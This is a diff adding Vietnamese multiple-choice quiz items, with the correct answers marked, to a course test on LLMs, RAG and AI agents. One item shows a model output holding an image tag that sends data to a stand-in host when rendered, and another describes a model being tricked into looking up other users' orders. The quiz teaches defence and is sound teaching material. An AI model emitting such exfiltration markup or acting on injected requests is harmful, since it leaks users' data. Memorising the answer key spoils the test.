@@ -167,3 +167,59 @@ title: Test tuần 4: LLM, RAG và AI Agent
 - [ ] Đợi đủ câu rồi hiện một lần
 
 > Chữ hiện dần.
+
+## Trợ lý trả lời đúng tiếng Anh nhưng tìm tài liệu tiếng Việt kém. Kiểm gì đầu tiên?
+- [ ] Nhiệt độ của mô hình sinh có đang đặt quá cao
+- [ ] Chỉ mục HNSW có được tạo lại hằng đêm hay không
+- [x] Mô hình embedding có hỗ trợ tốt tiếng Việt không
+- [ ] Số token đầu ra có đủ cho câu tiếng Việt không
+> Đo recall@k trên câu hỏi tiếng Việt để xác nhận.
+
+## Người dùng hỏi mã lỗi `E-4012`, tìm theo vector trả về đoạn về `E-4021`. Thêm gì?
+- [ ] Cắt tài liệu thành các đoạn dài hơn
+- [ ] Tăng số chiều của vector embedding
+- [x] Tìm theo từ khóa và trộn hai kết quả
+- [ ] Dặn mô hình đọc kỹ từng chữ số
+> Embedding yếu với chuỗi chính xác.
+
+## `stop_reason` là `max_tokens` mà mã vẫn `json.loads` kết quả. Sẽ gặp gì?
+- [x] JSON bị cắt giữa chừng nên đọc lỗi
+- [ ] JSON đúng nhưng mô hình viết ngắn lại
+- [ ] Lỗi mạng vì phản hồi vượt kích thước
+- [ ] Mô hình tự đóng ngoặc cho đủ cú pháp
+> Phải kiểm lý do dừng trước khi dùng kết quả.
+
+## Muốn mô hình viết theo giọng thương hiệu. Bước đầu tiên?
+- [x] Mô tả giọng và đưa vài ví dụ trong lời nhắc
+- [ ] Fine-tune ngay trên toàn bộ email đã từng gửi
+- [ ] Đổi mô hình embedding sang loại mới hơn
+- [ ] Dựng RAG để tra các bài viết mỗi lần trả lời
+> Thử cách rẻ và sửa nhanh trước. Fine-tune khi lời nhắc không đủ.
+
+## Công cụ `tra_don(user_id, ma_don)` để mô hình tự điền `user_id`. Lỗ hổng?
+- [ ] Câu trả lời dài thêm vì có mã người dùng
+- [ ] Bộ đệm lời nhắc không còn dùng được nữa
+- [x] Có thể bị dụ tra đơn của người khác
+- [ ] Mô hình thường quên điền tham số này
+> Danh tính phải lấy từ phiên đăng nhập ở mã.
+
+## Câu trả lời của mô hình chứa `<img src="http://x/?d=...">` được hiển thị thẳng. Nguy cơ?
+- [x] Dữ liệu bị gửi đi khi trình duyệt tải ảnh
+- [ ] Lịch sử hội thoại bị cắt ngắn ở lượt kế tiếp
+- [ ] Ảnh làm mô hình tính thêm nhiều token hơn
+- [ ] Trang bị chậm vì ảnh ngoài có dung lượng lớn
+> Coi đầu ra mô hình như dữ liệu không tin cậy.
+
+## Agent chạy 60 bước, hóa đơn tăng vọt. Chốt nào cần có từ đầu?
+- [x] Giới hạn số bước và ngân sách mỗi phiên
+- [ ] Lời nhắc yêu cầu agent làm việc tiết kiệm
+- [ ] Ghi log chi tiết để xem lại vào cuối tháng
+- [ ] Mô hình lớn hơn để ít phải suy nghĩ hơn
+> Chốt cứng trong mã; log chỉ cho biết khi tiền đã tiêu.
+
+## Muốn biết chỉ mục gần đúng có làm giảm chất lượng không. Đo gì?
+- [x] So kết quả với tìm chính xác trên cùng câu hỏi
+- [ ] Đo thời gian trả lời trung bình trước và sau
+- [ ] Hỏi mô hình xem đoạn lấy về có đủ không
+- [ ] Đếm số đoạn trong kho có vector bị trùng nhau
+> Recall so với tìm chính xác cho biết phần mất đi.
